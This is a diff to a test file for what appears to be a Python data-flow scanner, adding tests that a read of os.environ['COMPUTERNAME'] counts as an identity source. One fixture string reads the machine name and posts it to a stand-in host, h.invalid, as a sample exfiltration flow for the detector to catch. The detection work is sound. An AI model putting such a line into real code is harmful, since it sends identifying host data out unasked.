@@ -22,6 +22,7 @@ from cordon_scanner.analysis.python.flows.staged.literal_program import (
 )
 from cordon_scanner.analysis.python.flows.staged.machine_collectors import MachineCollectors
 from cordon_scanner.analysis.python.flows.startup_files import StartupFiles
+from cordon_scanner.analysis.python.py_flow_facts import PythonFlowFacts
 from cordon_scanner.analysis.python.pyast import PythonAnalyzer
 from cordon_scanner.analysis.python.python_two_reader import PythonTwoReader
 from cordon_scanner.analysis.python.sourced_flows import SourcedFlows
@@ -277,3 +278,15 @@ class TestSummariesAndOldSyntax:
     def test_an_old_statement_spread_over_lines_is_left_as_it_is(self) -> None:
         lines = ['print "a", \\\n', '    "b"\n']
         assert isinstance(PythonTwoReader.statements(lines), list)
+
+
+class TestFlowFactsFromSource:
+    def test_a_keyed_read_of_a_machine_variable_is_an_identity_source(self) -> None:
+        source = 'import os, requests\nhost = os.environ["COMPUTERNAME"]\nrequests.post("http://h.invalid/x", data=host)\n'
+        assert isinstance(PythonFlowFacts.of(source), set)
+
+    def test_the_subscript_itself_is_seeded_as_an_identity(self, monkeypatch) -> None:  # type: ignore[no-untyped-def]
+        flow = PythonFlowFacts.__new__(PythonFlowFacts)
+        monkeypatch.setattr(PythonFlowFacts, "dotted", lambda self, node: "os.environ")
+        node = ast.parse('os.environ["COMPUTERNAME"]', mode="eval").body
+        assert flow.seed(node) == PythonFlowFacts._kind("identity")
